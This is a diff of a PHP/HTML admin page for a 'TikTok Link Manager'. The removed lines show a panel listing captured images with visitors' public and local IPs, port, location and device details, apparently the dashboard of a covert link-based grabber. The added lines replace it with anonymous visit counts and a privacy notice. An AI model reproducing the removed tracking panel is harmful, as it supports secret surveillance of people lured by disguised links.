-        .info-row { display: flex; justify-content: space-between; font-size: 11px; margin-top: 6px; color: var(--text-muted); }
-        .info-row span { color: #cbd5e1; }
-        .code-badge { color: var(--accent); font-family: monospace; font-weight: bold; }
-
-        footer { text-align: center; margin-top: 40px; font-size: 11px; color: var(--text-muted); border-top: 1px solid var(--border-color); padding-top: 20px; }
-        footer span { color: var(--accent); font-weight: 600; }
-    </style>
-    <script>
-        function copyText(text, btnElement) {
-            navigator.clipboard.writeText(text).then(() => {
-                const original = btnElement.innerText;
-                btnElement.innerText = "Copied";
-                btnElement.style.background = "#10b981";
-                setTimeout(() => {
-                    btnElement.innerText = original;
-                    btnElement.style.background = "";
-                }, 2000);
-            });
-        }
-    </script>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Control Panel - TikTok Link Manager</title>
+<style>
+:root{--bg:#0b0f17;--card:#131b2e;--border:#263247;--text:#e2e8f0;--muted:#94a3b8;--accent:#6366f1;--danger:#ef4444}
+*{box-sizing:border-box}
+body{margin:0;padding:28px 15px;min-height:100vh;background:var(--bg);color:var(--text);font-family:system-ui,-apple-system,sans-serif}
+.wrapper{max-width:1050px;margin:auto;display:grid;gap:22px}
+.section{background:var(--card);border:1px solid var(--border);border-radius:14px;padding:24px;box-shadow:0 10px 25px #0003}
+h1{font-size:23px;margin:0 0 8px}
+h2{font-size:14px;text-transform:uppercase;letter-spacing:.08em;color:var(--muted);margin:0 0 18px;padding-bottom:10px;border-bottom:1px solid var(--border)}
+.form-grid{display:grid;gap:12px}
+input{width:100%;padding:12px 14px;border:1px solid var(--border);border-radius:8px;background:#020617;color:#fff;font-size:14px}
+label{display:block;margin:4px 0 6px;color:var(--muted);font-size:12px}
+.btn{display:inline-flex;align-items:center;justify-content:center;min-height:44px;padding:0 20px;border:0;border-radius:8px;background:var(--accent);color:#fff;font-weight:650;text-decoration:none;cursor:pointer}
+.btn:hover{filter:brightness(1.1)}
+.btn-secondary{background:#334155}
+.btn-danger{background:var(--danger)}
+.result,.notice{margin-top:15px;padding:14px;border:1px solid var(--border);border-radius:9px;background:#020617}
+.notice{margin:0 0 18px}
+.error{border-color:#7f1d1d;color:#fecaca}
+.success{border-color:#14532d;color:#bbf7d0}
+.row{display:flex;gap:8px}
+.row input{flex:1;min-width:0}
+.table-wrap{overflow-x:auto}
+table{width:100%;border-collapse:collapse;font-size:13px}
+th,td{text-align:left;padding:12px;border-bottom:1px solid var(--border);vertical-align:top}
+th{color:var(--muted);font-weight:600}
+a{color:#a5b4fc}
+.muted{color:var(--muted)}
+footer{text-align:center;color:var(--muted);font-size:12px;padding:22px}
+@media(max-width:600px){.section{padding:17px}.row{flex-direction:column}.row .btn{width:100%}}
+</style>
+<script>
+function copyLink(){
+    const field=document.getElementById('generated-link');
+    if(!field)return;
+    field.select();
+    field.setSelectionRange(0,field.value.length);
+    if(navigator.clipboard && window.isSecureContext){
+        navigator.clipboard.writeText(field.value).then(()=>alert('Link copied.'));
+    }else{
+        document.execCommand('copy');
+        alert('Link copied.');
+    }
+}
+</script>
 </head>
 <body>
-    <div class="wrapper">
-        
-        <div class="section-box">
-            <h2>Generate TikTok Link</h2>
-            <form method="POST" enctype="multipart/form-data" class="form-grid">
-                <input type="text" name="target_url" placeholder="TikTok Video URL..." required>
-                <input type="text" name="sender_name" placeholder="Sender Name (e.g. azez)">
-                
-                <div>
-                    <label style="font-size: 11px; color: var(--text-muted); display: block; margin-bottom: 4px;">Sender Avatar Image:</label>
-                    <input type="file" name="avatar_file" accept="image/*">
-                    <input type="text" name="sender_avatar_url" placeholder="Or paste Avatar URL..." style="margin-top: 6px;">
-                </div>
+<div class="wrapper">
+    <section class="section">
+        <h1>TikTok Link Manager</h1>
+        <p class="muted">Create share links and view anonymous visit counts.</p>
+    </section>
 
-                <div>
-                    <label style="font-size: 11px; color: var(--text-muted); display: block; margin-bottom: 4px;">Background Blur Image (Optional):</label>
-                    <input type="file" name="bg_file" accept="image/*">
-                    <input type="text" name="bg_image_url" placeholder="Or paste Background URL..." style="margin-top: 6px;">
-                </div>
+    <?php if ($error !== ''): ?><div class="notice error"><?= e($error) ?></div><?php endif; ?>
 
-                <button type="submit" name="create" class="btn">Generate Link</button>
-            </form>
+    <section class="section">
+        <h2>Generate TikTok Link</h2>
+        <form method="post" enctype="multipart/form-data" class="form-grid">
+            <input type="hidden" name="csrf_token" value="<?= e(csrfToken()) ?>">
+            <input type="url" name="target_url" placeholder="https://www.tiktok.com/..." required>
+            <input type="text" name="sender_name" placeholder="Sender name (optional)" maxlength="80">
+            <div>
+                <label>Sender avatar image (optional)</label>
+                <input type="file" name="avatar_file" accept="image/jpeg,image/png,image/webp,image/gif">
+                <input type="url" name="sender_avatar_url" placeholder="Or paste an avatar image URL" style="margin-top:8px">
+            </div>
+            <div>
+                <label>Background image (optional)</label>
+                <input type="file" name="bg_file" accept="image/jpeg,image/png,image/webp,image/gif">
+                <input type="url" name="bg_image_url" placeholder="Or paste a background image URL" style="margin-top:8px">
+            </div>
+            <button type="submit" name="create" value="1" class="btn">Generate Link</button>
+        </form>
 
-            <?php if (!empty($generated_link)): ?>
-                <div class="result-panel">
-                    <label>Active Link:</label>
-                    <div class="flex-row">
-                        <input type="text" readonly value="<?php echo htmlspecialchars($generated_link); ?>">
-                        <button type="button" class="btn btn-secondary" onclick="copyText('<?php echo htmlspecialchars($generated_link); ?>', this)">Copy</button>
-                    </div>
-                </div>
-            <?php endif; ?>
-        </div>
+        <?php if ($generatedLink !== ''): ?>
+        <div class="result">
+            <label for="generated-link">Your share link</label>
+            <div class="row">
+                <input id="generated-link" type="text" readonly value="<?= e($generatedLink) ?>">
+                <button type="button" class="btn btn-secondary" onclick="copyLink()">Copy</button>
+            </div>
+        </div>
+        <?php endif; ?>
+    </section>
 
-        <div class="section-box">
-            <h2>Captured Gallery & Details</h2>
-            <form method="GET" style="margin-bottom: 15px; display: flex; gap: 8px;">
-                <input type="text" name="track" placeholder="Filter by code..." value="<?php echo htmlspecialchars($filter_code); ?>" style="flex:1; background:#020617; border:1px solid var(--border-color); border-radius:8px; padding:10px; color:#fff; outline:none;">
-                <button type="submit" class="btn" style="height:42px;">Filter</button>
-                <?php if(!empty($filter_code)): ?>
-                    <a href="/" class="btn btn-danger" style="height:42px; text-decoration:none; display:flex; align-items:center;">Reset</a>
-                <?php endif; ?>
-            </form>
+    <section class="section">
+        <h2>Links and Visit Statistics</h2>
+        <form method="get" class="row" style="margin-bottom:16px">
+            <input type="text" name="track" placeholder="Filter by link code" value="<?= e($filterCode) ?>">
+            <button type="submit" class="btn">Filter</button>
+            <?php if ($filterCode !== ''): ?><a href="<?= e(strtok((string)$_SERVER['REQUEST_URI'], '?')) ?>" class="btn btn-danger">Reset</a><?php endif; ?>
+        </form>
 
-            <?php if (empty($captures)): ?>
-                <p style="text-align: center; color: var(--text-muted); padding: 30px;">No captures recorded.</p>
-            <?php else: ?>
-                <div class="gallery-grid">
-                    <?php foreach ($captures as $cap): ?>
-                        <div class="card-img">
-                            <a href="<?php echo $cap['image_data']; ?>" target="_blank">
-                                <img src="<?php echo $cap['image_data']; ?>" alt="Capture">
-                            </a>
-                            <div class="info-row" style="margin-top:10px;">
-                                <span>Code:</span> <span class="code-badge"><?php echo htmlspecialchars($cap['code']); ?></span>
-                            </div>
-                            <div class="info-row">
-                                <span>Public IP:</span> <span style="color:#38bdf8;"><?php echo htmlspecialchars($cap['public_ip']); ?></span>
-                            </div>
-                            <div class="info-row">
-                                <span>Local IP:</span> <span><?php echo htmlspecialchars($cap['local_ip']); ?></span>
-                            </div>
-                            <div class="info-row">
-                                <span>Port:</span> <span><?php echo htmlspecialchars($cap['port']); ?></span>
-                            </div>
-                            <div class="info-row">
-                                <span>Location:</span> <span style="color:#10b981;"><?php echo htmlspecialchars($cap['location']); ?></span>
-                            </div>
-                            <div class="info-row">
-                                <span>Device:</span> <span><?php echo htmlspecialchars($cap['device_info']); ?></span>
-                            </div>
-                            <div class="info-row" style="border-top:1px solid var(--border-color); padding-top:6px; margin-top:8px;">
-                                <span>Time:</span> <span><?php echo htmlspecialchars($cap['created_at']); ?></span>
-                            </div>
-                        </div>
-                    <?php endforeach; ?>
-                </div>
-            <?php endif; ?>
-        </div>
-
-    </div>
-
-    <footer>
-        <p>Core Engine <span>azeez</span> &copy; 2026</p>
-    </footer>
+        <?php if (!$links): ?>
+            <p class="muted">No links found.</p>
+        <?php else: ?>
+        <div class="table-wrap">
+            <table>
+                <thead><tr><th>Code</th><th>Sender</th><th>Visits</th><th>Created</th><th>Last visit</th><th>Target</th></tr></thead>
+                <tbody>
+                <?php foreach ($links as $item): ?>
+                    <tr>
+                        <td><strong><?= e($item['code']) ?></strong></td>
+                        <td><?= e($item['sender_name']) ?></td>
+                        <td><?= (int)$item['visit_count'] ?></td>
+                        <td><?= e($item['created_at']) ?></td>
+                        <td><?= e($item['last_visit'] ?? '—') ?></td>
+                        <td><a href="<?= e($item['target_url']) ?>" target="_blank" rel="noopener noreferrer">Open TikTok</a></td>
+                    </tr>
+                <?php endforeach; ?>
+                </tbody>
+            </table>
+        </div>
+        <?php endif; ?>
+        <p class="muted" style="font-size:12px;margin-top:14px">Privacy: this application stores the link code and visit time only. It does not take photos or collect IP addresses, local network details, or device fingerprints.</p>
+    </section>
+</div>
+<footer>Core Engine <strong>azeez</strong> &copy; <?= date('Y') ?></footer>
 </body>
 </html>
